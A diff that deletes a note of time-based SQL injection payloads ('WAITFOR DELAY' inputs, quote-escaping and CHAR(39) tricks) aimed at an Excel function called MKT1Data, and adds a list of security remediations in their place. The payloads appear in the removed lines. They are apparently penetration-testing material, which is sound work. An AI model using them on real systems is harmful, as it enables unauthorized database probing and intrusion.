@@ -1,18 +1,14 @@
-✅ Correct Way to Inject (Excel-Safe Payloads)
-🔹 Method 1: Escape quotes properly
-
-Use double quotes inside string:
-
-=MKT1Data("EURUSD""; WAITFOR DELAY '0:0:5'--","2024-01-01","2024-01-10","NY","FX")
-🔹 Method 2: Use CHAR() encoding
-=MKT1Data("EURUSD"&CHAR(39)&"; WAITFOR DELAY '0:0:5'--","2024-01-01","2024-01-10","NY","FX")
-
-👉 CHAR(39) = '
-
-🔹 Method 3: Partial Injection (Best Approach)
-
-Instead of breaking syntax:
-
-=MKT1Data("EURUSD' WAITFOR DELAY '0:0:5'","2024-01-01","2024-01-10","NY","FX")
-🔹 Method 4: Inject in Additional Options (EASIEST)
-=MKT1Data("EURUSD","2024-01-01","2024-01-10","NY","FX","id=MKT1_ID;dates=wk;holidayCal=BMA""; WAITFOR DELAY '0:0:5'--")
+Use parameterized queries and avoid dynamic SQL concatenation.
+Store secrets securely and restrict access to configuration files.
+Disable directory browsing on the web server.
+Sanitize CSV outputs and prefix dangerous characters.
+Fix SSL/TLS configuration by disabling weak protocols and ciphers.
+Allow only whitelisted file types with strict server-side validation.
+Encode output and sanitize user inputs to prevent HTML injection.
+Implement rate limiting and request throttling on sensitive endpoints.
+Enforce HTTPS with secure transport configurations.
+Validate all user inputs using centralized server-side validation.
+Add missing security headers like CSP, HSTS, X-Frame-Options, etc.
+Enforce server-side validation for all business logic rules.
+Disable detailed error messages and use generic error handling.
+Restrict CORS policy to trusted origins only.
